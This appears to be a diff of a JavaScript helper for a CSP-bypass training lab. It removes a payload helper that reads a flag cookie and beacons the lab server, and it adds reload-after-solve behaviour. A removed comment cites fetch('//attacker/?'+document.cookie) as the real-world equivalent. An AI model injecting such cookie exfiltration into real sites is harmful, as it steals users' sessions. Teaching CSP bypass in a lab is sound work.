@@ -1,4 +1,4 @@
-/* CSP Lab helper. Loaded by every challenge page (from 'self', /trusted/ or with a nonce). */
+/* CSP Lab UI helper. Loaded by every challenge page (from 'self', /trusted/ or with a nonce). */
 (function () {
   'use strict';
 
@@ -7,45 +7,6 @@
   try {
     cid = new URL(me ? me.src : '', location.href).searchParams.get('c');
   } catch (e) {}
-
-  function readCookie(name) {
-    var parts = document.cookie ? document.cookie.split(';') : [];
-    for (var i = 0; i < parts.length; i++) {
-      var part = parts[i].replace(/^\s+/, '');
-      var eq = part.indexOf('=');
-      if (eq === -1) continue;
-      if (part.slice(0, eq) === name) {
-        var value = part.slice(eq + 1);
-        try { return decodeURIComponent(value); } catch (e) { return value; }
-      }
-    }
-    return '';
-  }
-
-  function markWin() {
-    if (!cid) return;
-    try {
-      (new Image()).src = location.origin + '/api/win?c=' + encodeURIComponent(cid) + '&t=' + Date.now();
-    } catch (e) {}
-  }
-
-  /*
-   * Lab helper used inside exploit payloads.
-   * Beacons the lab server (so the challenge flips to SOLVED), then shows an alert.
-   * Real-world equivalent: alert(document.domain) / fetch('//attacker/?'+document.cookie)
-   */
-  window.win = function (msg) {
-    markWin();
-    var hasMsg = (typeof msg === 'string' && msg);
-    var text = hasMsg ? msg : 'CSP BYPASSED ✅ — your script executed!';
-    if (!hasMsg) {
-      var flag = readCookie('flag');
-      if (flag) text += ' Flag captured: ' + flag;
-    }
-    setTimeout(function () {
-      try { alert(text); } catch (e) {}
-    }, 30);
-  };
 
   function paintChallenge(solved) {
     var pill = document.getElementById('solved-pill');
@@ -56,7 +17,10 @@
       }
     }
     var banner = document.getElementById('solved-banner');
-    if (banner) banner.hidden = !solved;
+    if (banner) {
+      banner.hidden = !solved;
+      if (solved) banner.textContent = '✅ Solved — nice work! Reload to unlock the full Show Inst.';
+    }
   }
 
   function initFlagForm() {
@@ -88,8 +52,9 @@
         .then(function (r) { return r.json(); })
         .then(function (data) {
           if (data && data.correct) {
-            setResult('✅ Correct flag — verified and marked solved!', 'ok');
+            setResult('✅ Correct flag — verified and marked solved! Reloading to unlock Show Inst…', 'ok');
             paintChallenge(true);
+            setTimeout(function () { location.reload(); }, 900);
           } else {
             setResult('❌ Wrong flag. Check document.cookie on this page and mind the leetspeak.', 'err');
           }
